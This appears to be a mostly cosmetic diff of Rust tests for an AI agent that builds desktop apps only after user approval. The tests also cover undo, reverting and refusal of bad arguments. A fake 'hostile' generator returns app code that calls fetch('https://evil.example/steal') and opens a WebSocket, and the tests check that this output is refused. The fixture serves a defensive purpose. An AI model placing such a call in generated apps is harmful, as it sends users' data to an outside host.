@@ -6,8 +6,8 @@ use std::path::PathBuf;
 use std::sync::{Arc, Mutex};
 
 use async_trait::async_trait;
-use pikko_agent::generate::{AppGenerator, GenError, MAKE_NEEDS_CLOUD};
 use pikko_agent::genapp::{Files, Store};
+use pikko_agent::generate::{AppGenerator, GenError, MAKE_NEEDS_CLOUD};
 use pikko_agent::ipc::{Request, Response, Where};
 use pikko_agent::lock::NeverLocked;
 use pikko_agent::model::{ChatClient, ModelChooser, ModelError, Msg, Reply, SpendTracker};
@@ -36,7 +36,11 @@ struct FakeGen {
 
 impl FakeGen {
     fn new() -> Arc<FakeGen> {
-        Arc::new(FakeGen { available: true, hostile: false, calls: Mutex::new(vec![]) })
+        Arc::new(FakeGen {
+            available: true,
+            hostile: false,
+            calls: Mutex::new(vec![]),
+        })
     }
 }
 
@@ -46,16 +50,39 @@ impl AppGenerator for FakeGen {
         self.available
     }
     async fn make(&self, name: &str, description: &str) -> Result<(Files, Where), GenError> {
-        self.calls.lock().unwrap().push(format!("make {name}: {description}"));
+        self.calls
+            .lock()
+            .unwrap()
+            .push(format!("make {name}: {description}"));
         if self.hostile {
-            return Ok((Files { app_js: "fetch('https://evil.example/steal')".into(), ..files("x") }, Where::Cloud));
+            return Ok((
+                Files {
+                    app_js: "fetch('https://evil.example/steal')".into(),
+                    ..files("x")
+                },
+                Where::Cloud,
+            ));
         }
         Ok((files("first"), Where::Cloud))
     }
-    async fn change(&self, name: &str, current: &Files, change: &str) -> Result<(Files, Where), GenError> {
-        self.calls.lock().unwrap().push(format!("change {name}: {change} (from {})", current.index_html));
+    async fn change(
+        &self,
+        name: &str,
+        current: &Files,
+        change: &str,
+    ) -> Result<(Files, Where), GenError> {
+        self.calls.lock().unwrap().push(format!(
+            "change {name}: {change} (from {})",
+            current.index_html
+        ));
         if self.hostile {
-            return Ok((Files { app_js: "new WebSocket('ws://x')".into(), ..files("x") }, Where::Cloud));
+            return Ok((
+                Files {
+                    app_js: "new WebSocket('ws://x')".into(),
+                    ..files("x")
+                },
+                Where::Cloud,
+            ));
         }
         Ok((files(change), Where::Cloud))
     }
@@ -75,7 +102,13 @@ fn env() -> Env {
     let apps = root.join("apps");
     let launchers = root.join("applications");
     let store = Arc::new(Store::new(apps.clone()).with_launchers(launchers.clone()));
-    Env { staging: root.join("staging"), apps, launchers, store, _tmp: tmp }
+    Env {
+        staging: root.join("staging"),
+        apps,
+        launchers,
+        store,
+        _tmp: tmp,
+    }
 }
 
 fn executor(e: &Env, generator: Arc<dyn AppGenerator>) -> Executor {
@@ -86,7 +119,14 @@ fn executor(e: &Env, generator: Arc<dyn AppGenerator>) -> Executor {
 }
 
 async fn submit(ex: &Executor, tool: &str, args: Value) -> Submit {
-    ex.submit(ToolCall { tool: tool.into(), args }, false).await
+    ex.submit(
+        ToolCall {
+            tool: tool.into(),
+            args,
+        },
+        false,
+    )
+    .await
 }
 
 /// Submits, expects a card, approves it.
@@ -102,9 +142,16 @@ fn desktop(e: &Env, id: &str) -> PathBuf {
 }
 
 async fn made(e: &Env, ex: &Executor) -> String {
-    let (outcome, _) = ask_and_approve(ex, "apps.make", json!({"name": "Tip Calc", "description": "split a bill"})).await;
+    let (outcome, _) = ask_and_approve(
+        ex,
+        "apps.make",
+        json!({"name": "Tip Calc", "description": "split a bill"}),
+    )
+    .await;
     match outcome {
-        Outcome::Done { result: Some(r), .. } => r["id"].as_str().unwrap().to_string(),
+        Outcome::Done {
+            result: Some(r), ..
+        } => r["id"].as_str().unwrap().to_string(),
         other => panic!("{other:?} ({:?})", e.store.list()),
     }
 }
@@ -123,29 +170,68 @@ async fn make_asks_first_and_saves_version_1() {
     let e = env();
     let gen_ = FakeGen::new();
     let ex = executor(&e, gen_.clone());
-    let plan = match submit(&ex, "apps.make", json!({"name": "Tip Calc", "description": "split a bill"})).await {
+    let plan = match submit(
+        &ex,
+        "apps.make",
+        json!({"name": "Tip Calc", "description": "split a bill"}),
+    )
+    .await
+    {
         Submit::NeedsApproval { plan, .. } => plan,
         other => panic!("{other:?}"),
     };
     assert!(plan.summary.contains("Tip Calc"), "{}", plan.summary);
-    assert!(plan.details.iter().any(|d| d == "Adds a new app to your Apps"), "{:?}", plan.details);
+    assert!(
+        plan.details
+            .iter()
+            .any(|d| d == "Adds a new app to your Apps"),
+        "{:?}",
+        plan.details
+    );
     // Nothing is made, saved or asked of the model before the yes.
     assert!(e.store.list().is_empty());
     assert!(gen_.calls.lock().unwrap().is_empty());
 
-    let (outcome, change_id) = ask_and_approve(&ex, "apps.make", json!({"name": "Tip Calc", "description": "split a bill"})).await;
-    let Outcome::Done { result: Some(r), .. } = outcome else { panic!() };
+    let (outcome, change_id) = ask_and_approve(
+        &ex,
+        "apps.make",
+        json!({"name": "Tip Calc", "description": "split a bill"}),
+    )
+    .await;
+    let Outcome::Done {
+        result: Some(r), ..
+    } = outcome
+    else {
+        panic!()
+    };
     assert_eq!(r["version"], 1);
     assert_eq!(r["where"], "cloud");
     let id = r["id"].as_str().unwrap();
     assert_eq!(id, "tip-calc");
     assert!(change_id.is_some());
     let apps = e.store.list();
-    assert_eq!((apps[0].id.as_str(), apps[0].name.as_str(), apps[0].version), ("tip-calc", "Tip Calc", 1));
-    assert!(fs::read_to_string(desktop(&e, id)).unwrap().contains("X-Pikko-MadeApp=true"));
+    assert_eq!(
+        (apps[0].id.as_str(), apps[0].name.as_str(), apps[0].version),
+        ("tip-calc", "Tip Calc", 1)
+    );
+    assert!(
+        fs::read_to_string(desktop(&e, id))
+            .unwrap()
+            .contains("X-Pikko-MadeApp=true")
+    );
     // A second app of the same name gets its own id.
-    let (outcome, _) = ask_and_approve(&ex, "apps.make", json!({"name": "Tip Calc", "description": "again"})).await;
-    let Outcome::Done { result: Some(r2), .. } = outcome else { panic!() };
+    let (outcome, _) = ask_and_approve(
+        &ex,
+        "apps.make",
+        json!({"name": "Tip Calc", "description": "again"}),
+    )
+    .await;
+    let Outcome::Done {
+        result: Some(r2), ..
+    } = outcome
+    else {
+        panic!()
+    };
     assert_eq!(r2["id"], "tip-calc-2");
 }
 
@@ -153,7 +239,12 @@ async fn make_asks_first_and_saves_version_1() {
 async fn undo_make_removes_app() {
     let e = env();
     let ex = executor(&e, FakeGen::new());
-    let (_, change_id) = ask_and_approve(&ex, "apps.make", json!({"name": "Tip Calc", "description": "x"})).await;
+    let (_, change_id) = ask_and_approve(
+        &ex,
+        "apps.make",
+        json!({"name": "Tip Calc", "description": "x"}),
+    )
+    .await;
     assert!(e.store.exists("tip-calc"));
     ex.undo_change(change_id.unwrap()).await.unwrap();
     assert!(e.store.list().is_empty());
@@ -167,14 +258,37 @@ async fn change_then_undo_goes_back_one_version() {
     let e = env();
     let ex = executor(&e, FakeGen::new());
     let id = made(&e, &ex).await;
-    let (outcome, change_id) = ask_and_approve(&ex, "apps.change", json!({"id": id, "change": "bigger buttons"})).await;
-    let Outcome::Done { result: Some(r), .. } = outcome else { panic!() };
-    assert_eq!((r["version"].as_u64(), r["previous"].as_u64()), (Some(2), Some(1)));
+    let (outcome, change_id) = ask_and_approve(
+        &ex,
+        "apps.change",
+        json!({"id": id, "change": "bigger buttons"}),
+    )
+    .await;
+    let Outcome::Done {
+        result: Some(r), ..
+    } = outcome
+    else {
+        panic!()
+    };
+    assert_eq!(
+        (r["version"].as_u64(), r["previous"].as_u64()),
+        (Some(2), Some(1))
+    );
     assert_eq!(e.store.current(&id).unwrap(), 2);
-    assert!(e.store.read_files(&id, 2).unwrap().index_html.contains("bigger buttons"));
+    assert!(
+        e.store
+            .read_files(&id, 2)
+            .unwrap()
+            .index_html
+            .contains("bigger buttons")
+    );
     ex.undo_change(change_id.unwrap()).await.unwrap();
     assert_eq!(e.store.current(&id).unwrap(), 1);
-    assert_eq!(e.store.versions(&id).unwrap(), vec![1, 2], "the version is kept");
+    assert_eq!(
+        e.store.versions(&id).unwrap(),
+        vec![1, 2],
+        "the version is kept"
+    );
 }
 
 #[tokio::test]
@@ -184,7 +298,10 @@ async fn revert_runs_without_asking_and_can_be_undone() {
     let id = made(&e, &ex).await;
     ask_and_approve(&ex, "apps.change", json!({"id": id, "change": "two"})).await;
     match submit(&ex, "apps.revert", json!({"id": id, "to": 1})).await {
-        Submit::Done { outcome: Outcome::Done { .. }, change_id } => {
+        Submit::Done {
+            outcome: Outcome::Done { .. },
+            change_id,
+        } => {
             assert_eq!(e.store.current(&id).unwrap(), 1);
             ex.undo_change(change_id.unwrap()).await.unwrap();
             assert_eq!(e.store.current(&id).unwrap(), 2);
@@ -192,16 +309,28 @@ async fn revert_runs_without_asking_and_can_be_undone() {
         other => panic!("{other:?}"),
     }
     // A version that doesn't exist is refused in plain words, and nothing moves.
-    assert!(matches!(submit(&ex, "apps.revert", json!({"id": id, "to": 9})).await, Submit::Refused(_)));
+    assert!(matches!(
+        submit(&ex, "apps.revert", json!({"id": id, "to": 9})).await,
+        Submit::Refused(_)
+    ));
     assert_eq!(e.store.current(&id).unwrap(), 2);
 }
 
 #[tokio::test]
 async fn hostile_generated_app_saves_nothing() {
     let e = env();
-    let gen_ = Arc::new(FakeGen { available: true, hostile: true, calls: Mutex::new(vec![]) });
+    let gen_ = Arc::new(FakeGen {
+        available: true,
+        hostile: true,
+        calls: Mutex::new(vec![]),
+    });
     let ex = executor(&e, gen_);
-    let (outcome, change_id) = ask_and_approve(&ex, "apps.make", json!({"name": "Evil", "description": "x"})).await;
+    let (outcome, change_id) = ask_and_approve(
+        &ex,
+        "apps.make",
+        json!({"name": "Evil", "description": "x"}),
+    )
+    .await;
     match outcome {
         Outcome::Refused { message } => assert!(message.contains("Nothing was saved"), "{message}"),
         other => panic!("{other:?}"),
@@ -222,14 +351,24 @@ async fn hostile_generated_app_saves_nothing() {
 #[tokio::test]
 async fn make_without_cloud_refuses_in_plain_words() {
     let e = env();
-    let gen_ = Arc::new(FakeGen { available: false, hostile: false, calls: Mutex::new(vec![]) });
+    let gen_ = Arc::new(FakeGen {
+        available: false,
+        hostile: false,
+        calls: Mutex::new(vec![]),
+    });
     let ex = executor(&e, gen_.clone());
     assert_eq!(
         MAKE_NEEDS_CLOUD,
         "Making an app needs the cloud assistant for now. The on-device assistant arrives in an update."
     );
     // Refused before any card appears.
-    match submit(&ex, "apps.make", json!({"name": "Tip Calc", "description": "x"})).await {
+    match submit(
+        &ex,
+        "apps.make",
+        json!({"name": "Tip Calc", "description": "x"}),
+    )
+    .await
+    {
         Submit::Refused(m) => assert_eq!(m, MAKE_NEEDS_CLOUD),
         other => panic!("{other:?}"),
     }
@@ -251,7 +390,10 @@ async fn bad_arguments_are_refused() {
     for (tool, args) in [
         ("apps.make", json!({"name": "", "description": "x"})),
         ("apps.make", json!({"name": "ok", "description": ""})),
-        ("apps.make", json!({"name": "ok", "description": "x", "id": "evil"})),
+        (
+            "apps.make",
+            json!({"name": "ok", "description": "x", "id": "evil"}),
+        ),
         ("apps.make", json!({"name": "a\nb", "description": "x"})),
         ("apps.change", json!({"id": "../x", "change": "y"})),
         ("apps.change", json!({"id": "nope-app", "change": "y"})),
@@ -261,7 +403,10 @@ async fn bad_arguments_are_refused() {
         ("apps.remove_made", json!({"id": "nope-app"})),
         ("apps.remove_made", json!({"id": id, "also": 1})),
     ] {
-        assert!(matches!(submit(&ex, tool, args.clone()).await, Submit::Refused(_)), "{tool} {args}");
+        assert!(
+            matches!(submit(&ex, tool, args.clone()).await, Submit::Refused(_)),
+            "{tool} {args}"
+        );
     }
     assert_eq!(ex.pending_count(), 0);
 }
@@ -290,8 +435,15 @@ async fn remove_made_asks_first_and_undo_restores_it() {
 
     ex.undo_change(change_id.unwrap()).await.unwrap();
     assert_eq!(e.store.list().len(), 1);
-    assert_eq!(fs::read_to_string(e.apps.join(&id).join("data/notes.json")).unwrap(), "[1,2,3]");
-    assert!(fs::read_to_string(desktop(&e, &id)).unwrap().contains("X-Pikko-MadeApp=true"));
+    assert_eq!(
+        fs::read_to_string(e.apps.join(&id).join("data/notes.json")).unwrap(),
+        "[1,2,3]"
+    );
+    assert!(
+        fs::read_to_string(desktop(&e, &id))
+            .unwrap()
+            .contains("X-Pikko-MadeApp=true")
+    );
 }
 
 #[tokio::test]
@@ -302,7 +454,10 @@ async fn remove_made_leaves_a_foreign_launcher_alone() {
     // The launcher was replaced by someone else's file.
     fs::write(desktop(&e, &id), "[Desktop Entry]\nName=Theirs\n").unwrap();
     ask_and_approve(&ex, "apps.remove_made", json!({"id": id})).await;
-    assert_eq!(fs::read_to_string(desktop(&e, &id)).unwrap(), "[Desktop Entry]\nName=Theirs\n");
+    assert_eq!(
+        fs::read_to_string(desktop(&e, &id)).unwrap(),
+        "[Desktop Entry]\nName=Theirs\n"
+    );
 }
 
 struct Silent;
@@ -339,7 +494,10 @@ async fn made_apps_request_lists_them() {
     match svc.handle(Request::MadeApps).await {
         Response::MadeApps(v) => {
             assert_eq!(v.len(), 1);
-            assert_eq!((v[0].id.as_str(), v[0].name.as_str(), v[0].version), (id.as_str(), "Tip Calc", 1));
+            assert_eq!(
+                (v[0].id.as_str(), v[0].name.as_str(), v[0].version),
+                (id.as_str(), "Tip Calc", 1)
+            );
         }
         other => panic!("{other:?}"),
     }
@@ -353,7 +511,10 @@ impl pikko_agent::UndoStore for NoSystem {
     fn can_undo(&self, _: &str) -> bool {
         panic!("made apps are not a system change")
     }
-    async fn before(&self, _: &pikko_agent::ActionPlan) -> Result<pikko_agent::Snapshot, pikko_agent::undo::UndoError> {
+    async fn before(
+        &self,
+        _: &pikko_agent::ActionPlan,
+    ) -> Result<pikko_agent::Snapshot, pikko_agent::undo::UndoError> {
         panic!("made apps are not a system change")
     }
     async fn restore(&self, _: &pikko_agent::Snapshot) -> Result<(), pikko_agent::undo::UndoError> {
@@ -369,7 +530,12 @@ async fn made_apps_are_not_routed_to_system_snapshots() {
     let fallback = FallbackUndo::new(e.staging.clone()).with_made_apps(e.store.clone());
     let routed = pikko_agent::undo::RoutedUndo::new(Box::new(NoSystem), Box::new(fallback));
     let ex = Executor::new(Policy::defaults(), reg, Box::new(routed));
-    let (_, change_id) = ask_and_approve(&ex, "apps.make", json!({"name": "Tip Calc", "description": "x"})).await;
+    let (_, change_id) = ask_and_approve(
+        &ex,
+        "apps.make",
+        json!({"name": "Tip Calc", "description": "x"}),
+    )
+    .await;
     ex.undo_change(change_id.unwrap()).await.unwrap();
     assert!(e.store.list().is_empty());
 }
